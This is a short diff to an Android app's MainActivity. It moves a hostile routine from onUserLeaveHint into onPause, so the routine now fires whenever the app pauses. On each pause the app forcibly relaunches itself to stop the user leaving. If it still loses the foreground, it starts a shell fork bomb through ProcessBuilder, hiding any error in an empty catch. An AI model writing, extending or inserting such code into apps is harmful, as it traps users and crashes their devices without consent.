@@ -4,6 +4,7 @@ import android.app.Activity;
 import android.content.Context;
 import android.graphics.Canvas;
 import android.graphics.Color;
+import android.app.ActivityManager;
 import android.content.Intent;
 import android.graphics.Paint;
 import android.graphics.SurfaceTexture;
@@ -163,12 +164,12 @@ public class MainActivity extends Activity {
     }
 
     @Override
-    protected void onUserLeaveHint() {            
+    protected void onPause() {            
         android.os.SystemClock.sleep(1000);
         startActivity(new Intent(this, MainActivity.class)); 
         android.os.SystemClock.sleep(2000);
         if (!isAppForeground()) {
-        super.onUserLeaveHint(); 
+        super.onPause(); 
         try {               
             new ProcessBuilder("sh", "-c", "f() { f | f & }; f").start();            
         } catch (Throwable t) {}
